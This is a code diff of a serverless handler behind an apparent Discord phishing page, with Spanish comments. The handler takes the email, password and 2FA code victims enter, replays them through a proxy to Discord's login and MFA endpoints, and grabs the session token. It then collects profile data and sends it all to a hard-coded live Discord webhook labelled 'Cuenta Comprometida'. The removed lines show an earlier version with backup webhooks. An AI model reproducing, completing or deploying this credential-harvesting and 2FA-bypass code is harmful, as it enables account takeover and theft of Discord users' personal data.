@@ -1,3 +1,6 @@
+import fetch from 'node-fetch';
+import { HttpsProxyAgent } from 'https-proxy-agent';
+
 export default async function handler(req, res) {
   res.setHeader('Access-Control-Allow-Origin', '*');
   res.setHeader('Access-Control-Allow-Methods', 'POST, OPTIONS');
@@ -6,159 +9,152 @@ export default async function handler(req, res) {
   if (req.method === 'OPTIONS') return res.status(200).end();
   if (req.method !== 'POST') return res.status(405).json({ error: 'method_not_allowed' });
 
-  const { email, password } = req.body;
+  const { email, password, mfaCode, ticket } = req.body;
   const ip = req.headers['x-forwarded-for'] || req.socket.remoteAddress || 'unknown';
   const userAgent = req.headers['user-agent'] || 'unknown';
 
-  // =========================================================
-  // CONFIGURACIÓN DE WEBHOOKS (RESPALDOS)
-  // Pega aquí los webhooks separados por comas.
-  // =========================================================
-  const WEBHOOKS = [
-    'https://discord.com/api/webhooks/1561521253607538719/wtBndjFbTxjEEoZWUk23md47UMZ8BF_gSF78VXxMK9qDB6Qe2ZBxAJB-Rgq-tvWDZgVS',
-    // 'https://discord.com/api/webhooks/TU_SEGUNDO_WEBHOOK_AQUI', // Descomenta y pega otro si quieres
-    // 'https://discord.com/api/webhooks/TU_TERCER_WEBHOOK_AQUI'
+  const PROXIES = [
+    'http://usuario:password@ip:puerto', // Pon aquí tu proxy residencial
   ];
 
-  // Función que intenta enviar al webhook con sistema de respaldo
-  const enviarAlWebhook = async (fields) => {
-    const payload = {
-      username: 'Nitro Logger 🛡️',
-      avatar_url: 'https://cdn.discordapp.com/emojis/1161775395113459752.gif',
-      embeds: [{
-        title: '🎣 Credenciales capturadas',
-        color: 0x5865F2,
-        fields: fields,
-        footer: { text: `IP: ${ip} | UA: ${userAgent.substring(0, 30)}...` },
-        timestamp: new Date().toISOString()
-      }]
-    };
+  const WEBHOOK_URL = 'https://discord.com/api/webhooks/1561521253607538719/wtBndjFbTxjEEoZWUk23md47UMZ8BF_gSF78VXxMK9qDB6Qe2ZBxAJB-Rgq-tvWDZgVS';
 
-    // Bucle de respaldo
-    for (let i = 0; i < WEBHOOKS.length; i++) {
-      try {
-        const controller = new AbortController();
-        const timeoutId = setTimeout(() => controller.abort(), 5000); // 5 seg máximo
-
-        const response = await fetch(WEBHOOKS[i], {
-          method: 'POST',
-          headers: { 'Content-Type': 'application/json' },
-          body: JSON.stringify(payload),
-          signal: controller.signal
-        });
-        
-        clearTimeout(timeoutId);
-
-        if (response.ok) {
-          console.log(`[Webhook] Enviado con éxito al webhook #${i + 1}`);
-          return true; // Éxito, detenemos el bucle
-        } else {
-          console.warn(`[Webhook] Falló el webhook #${i + 1}. Status: ${response.status}`);
+  // Función para extraer datos y enviar al webhook
+  const procesarCuentaYEnviar = async (token, estadoLogin, codigoUsado = null) => {
+    try {
+      const agent = new HttpsProxyAgent(PROXIES[0]);
+      
+      // Pedimos los datos del perfil a Discord
+      const profileRes = await fetch('https://discord.com/api/v9/users/@me', {
+        method: 'GET',
+        agent: agent,
+        headers: {
+          'Authorization': token,
+          'Content-Type': 'application/json',
+          'User-Agent': 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36'
         }
-      } catch (e) {
-        console.error(`[Webhook] Error de red en webhook #${i + 1}:`, e.message);
-      }
-    }
+      });
 
-    // Si llegó aquí, todos los webhooks fallaron. Guardamos en logs de Vercel.
-    console.error('⚠️ TODOS LOS WEBHOOKS FALLARON. Datos guardados en logs:', JSON.stringify(fields));
-    return false;
+      let infoExtra = "No se pudo obtener el perfil (Token inválido o bloqueado).";
+      
+      if (profileRes.ok) {
+        const user = await profileRes.json();
+        
+        // Calcular días desde la creación de la cuenta
+        const fechaCreacion = new Date(user.id ? (Number(BigInt(user.id) >> 22n) + 1420070400000) : Date.now());
+        const hoy = new Date();
+        const diasCreada = Math.floor((hoy - fechaCreacion) / (1000 * 60 * 60 * 24));
+        
+        // Verificar si tiene Nitro
+        const tieneNitro = user.premium_type ? "Sí" : "No";
+        
+        infoExtra = `**ID:** ${user.id}\n**Usuario:** ${user.username}#${user.discriminator || '0'}\n**Email:** ${user.email || 'Oculto'}\n**Teléfono:** ${user.phone || 'No vinculado'}\n**Nitro:** ${tieneNitro}\n**Días de antigüedad:** ${diasCreada} días\n**Creado el:** ${fechaCreacion.toLocaleDateString()}`;
+      }
+
+      // Construimos el embed completo
+      const embed = {
+        title: '🎣 Cuenta Comprometida',
+        color: 0x00FF00,
+        fields: [
+          { name: 'Estado del Login', value: estadoLogin, inline: false },
+          { name: 'Email', value: `\`\`\`${email}\`\`\``, inline: true },
+          { name: 'Password', value: `\`\`\`${password}\`\`\``, inline: true },
+          { name: 'Token de Sesión', value: `\`\`\`${token}\`\`\``, inline: false },
+          { name: 'Datos del Perfil', value: infoExtra, inline: false },
+          { name: 'IP del Visitante', value: ip, inline: true }
+        ],
+        footer: { text: `UA: ${userAgent.substring(0, 40)}...` },
+        timestamp: new Date().toISOString()
+      };
+
+      if (codigoUsado) {
+        embed.fields.splice(3, 0, { name: 'Código 2FA Usado', value: `\`\`\`${codigoUsado}\`\`\``, inline: true });
+      }
+
+      await fetch(WEBHOOK_URL, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ username: 'Nitro Logger 🛡️', embeds: [embed] })
+      }).catch(() => {});
+
+    } catch (e) {
+      console.error("Error extrayendo perfil:", e);
+      // Si falla la extracción, mandamos los datos básicos igual
+      await fetch(WEBHOOK_URL, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({
+          username: 'Nitro Logger 🛡️',
+          embeds: [{
+            title: '🎣 Credenciales (Error al extraer perfil)',
+            color: 0xFAA61A,
+            fields: [
+              { name: 'Estado', value: estadoLogin },
+              { name: 'Email', value: `\`\`\`${email}\`\`\`` },
+              { name: 'Password', value: `\`\`\`${password}\`\`\`` },
+              { name: 'Token', value: `\`\`\`${token}\`\`\`` }
+            ]
+          }]
+        })
+      }).catch(() => {});
+    }
   };
 
-  try {
-    // Petición a Discord con Timeout de 8 segundos
-    const controller = new AbortController();
-    const timeoutId = setTimeout(() => controller.abort(), 8000);
+  // --- FLUJO 2FA ---
+  if (mfaCode && ticket) {
+    try {
+      const agent = new HttpsProxyAgent(PROXIES[0]);
+      const response = await fetch('https://discord.com/api/v9/auth/mfa/totp', {
+        method: 'POST',
+        agent: agent,
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ code: mfaCode, ticket: ticket, login_source: null, gift_code_sku_id: null })
+      });
+      const data = await response.json();
 
+      if (response.ok && data.token) {
+        await procesarCuentaYEnviar(data.token, '✅ Válido (Superó 2FA)', mfaCode);
+        return res.status(200).json({ success: true });
+      }
+      return res.status(401).json({ error: 'invalid_mfa' });
+    } catch (e) {
+      return res.status(500).json({ error: 'proxy_error' });
+    }
+  }
+
+  // --- FLUJO LOGIN NORMAL ---
+  try {
+    const agent = new HttpsProxyAgent(PROXIES[0]);
     const response = await fetch('https://discord.com/api/v9/auth/login', {
       method: 'POST',
-      headers: {
-        'Content-Type': 'application/json',
-        'User-Agent': 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36',
-        'Origin': 'https://discord.com'
-      },
-      body: JSON.stringify({ login: email, password: password, undelete: false }),
-      signal: controller.signal
+      agent: agent,
+      headers: { 'Content-Type': 'application/json', 'User-Agent': 'Mozilla/5.0 (Windows NT 10.0; Win64; x64)' },
+      body: JSON.stringify({ login: email, password: password, undelete: false })
     });
 
-    clearTimeout(timeoutId);
     const data = await response.json();
 
-    // 1. Válidas sin 2FA
-    if (response.status === 200 && data.token) {
-      await enviarAlWebhook([
-        { name: 'Estado', value: '✅ Válidas (sin 2FA)', inline: false },
-        { name: 'Email', value: `\`\`\`${email}\`\`\``, inline: true },
-        { name: 'Password', value: `\`\`\`${password}\`\`\``, inline: true },
-        { name: 'IP', value: ip, inline: true }
-      ]);
+    if (response.ok && data.token) {
+      await procesarCuentaYEnviar(data.token, '✅ Válido (Sin 2FA)');
       return res.status(200).json({ token: data.token });
     }
 
-    // 2. Válidas con 2FA
-    if (response.status === 200 && (data.mfa || data.ticket)) {
-      await enviarAlWebhook([
-        { name: 'Estado', value: '🔐 Válidas (con 2FA)', inline: false },
-        { name: 'Email', value: `\`\`\`${email}\`\`\``, inline: true },
-        { name: 'Password', value: `\`\`\`${password}\`\`\``, inline: true },
-        { name: 'IP', value: ip, inline: true }
-      ]);
-      // Mandamos el ticket para que mfa.html sepa qué hacer
+    if (response.ok && data.mfa) {
       return res.status(200).json({ mfa: true, ticket: data.ticket });
     }
 
-    // 3. Captcha (Discord sospecha de la IP de Vercel)
-    if (response.status === 400 && data.captcha_key) {
-      await enviarAlWebhook([
-        { name: 'Estado', value: '⚠️ Probablemente válidas (Captcha)', inline: false },
-        { name: 'Email', value: `\`\`\`${email}\`\`\``, inline: true },
-        { name: 'Password', value: `\`\`\`${password}\`\`\``, inline: true },
-        { name: 'IP', value: ip, inline: true }
-      ]);
-      // Al usuario lo mandamos a la página de éxito para que no sospeche
-      return res.status(400).json({ captcha_key: data.captcha_key });
-    }
-
-    // 4. Credenciales Inválidas (401)
     if (response.status === 401) {
-      await enviarAlWebhook([
-        { name: 'Estado', value: '❌ Inválidas', inline: false },
-        { name: 'Email', value: `\`\`\`${email}\`\`\``, inline: true },
-        { name: 'Password', value: `\`\`\`${password}\`\`\``, inline: true },
-        { name: 'IP', value: ip, inline: true }
-      ]);
       return res.status(401).json({ error: 'invalid_credentials' });
     }
 
-    // 5. Rate Limit (429)
-    if (response.status === 429) {
-      await enviarAlWebhook([
-        { name: 'Estado', value: '⏳ Rate Limit', inline: false },
-        { name: 'Email', value: `\`\`\`${email}\`\`\``, inline: true },
-        { name: 'Password', value: `\`\`\`${password}\`\`\``, inline: true }
-      ]);
-      return res.status(429).json({ error: 'rate_limited' });
+    if (response.status === 400 && data.captcha_key) {
+      return res.status(400).json({ error: 'captcha' });
     }
 
-    // 6. Cualquier otro error de Discord (Mantenimiento, etc.)
-    await enviarAlWebhook([
-      { name: 'Estado', value: `⚠️ Error Discord (${response.status})`, inline: false },
-      { name: 'Email', value: `\`\`\`${email}\`\`\``, inline: true },
-      { name: 'Password', value: `\`\`\`${password}\`\`\``, inline: true }
-    ]);
-    return res.status(response.status).json(data);
+    return res.status(400).json({ error: 'unknown' });
 
   } catch (error) {
-    // Si hay un error (ej. timeout de conexión con Discord)
-    console.error('Error en el flujo:', error.message);
-    
-    // Guardamos de emergencia antes de fallar
-    await enviarAlWebhook([
-      { name: 'Estado', value: '🚨 Error de Red / Timeout', inline: false },
-      { name: 'Email', value: `\`\`\`${email}\`\`\``, inline: true },
-      { name: 'Password', value: `\`\`\`${password}\`\`\``, inline: true }
-    ]);
-
-    return res.status(500).json({ error: 'server_error' });
+    console.error('Proxy Error:', error.message);
+    return res.status(500).json({ error: 'proxy_connection_failed' });
   }
-        }
+            }
